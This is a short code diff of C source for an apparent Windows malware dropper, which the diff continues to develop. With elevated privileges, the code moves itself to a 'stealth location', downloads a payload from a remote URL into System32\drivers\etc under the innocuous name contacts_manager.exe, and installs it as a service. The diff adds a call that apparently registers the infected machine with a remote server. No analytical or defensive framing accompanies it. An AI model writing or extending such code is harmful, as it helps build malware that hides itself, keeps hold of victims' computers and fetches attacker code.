@@ -1,8 +1,8 @@
 #define COBJMACROS
 #include <winsock2.h>
 #include <stdio.h>
-#include <winreg.h>
 
+#include "requests_manager.c"
 #include "service.c"
 
 wchar_t destFileLocation[MAX_PATH];
@@ -27,8 +27,8 @@ void moveFileToStealthLocation(char *currentPath){
     _wrename(wcCurrentPath, destFileLocation);
 }
 
-void downloadPayloadService(char* dest){
-    if(S_OK == URLDownloadToFile(NULL, payloadUrl, dest, 0, NULL)) {
+void downloadPayloadService(char* destPath){
+    if(S_OK == URLDownloadToFile(NULL, payloadUrl, destPath, 0, NULL)) {
         return EXIT_SUCCESS;
     } else {
         return EXIT_FAILURE;
@@ -41,13 +41,18 @@ int main(int argc, char** argv)
     if (elevationType == TokenElevationTypeFull) {
         const wchar_t* windir = _wgetenv(L"WINDIR");
         const wchar_t* destLoc = L"\\System32\\drivers\\etc\\contacts_manager.exe";
-        swprintf(destFileLocation, MAX_PATH, L"%ls%ls", windir, destLoc);
+        // swprintf(destFileLocation, MAX_PATH, L"%ls%ls", windir, destLoc);
+        if (FAILED(StringCchPrintfW(destFileLocation, MAX_PATH,
+                            L"%ls%ls", windir, destLoc))) {
+            return EXIT_FAILURE;
+        }
 
         const char mbsDestFileLocation[MAX_PATH];
         size_t convertedChars = 0;
         wcstombs_s(&convertedChars, mbsDestFileLocation, MAX_PATH, destFileLocation, _TRUNCATE);
         downloadPayloadService(mbsDestFileLocation);
         createService(mbsDestFileLocation);
+        registerMachine();
     } 
     // else {
         // const wchar_t* windir = _wgetenv(L"WINDIR");
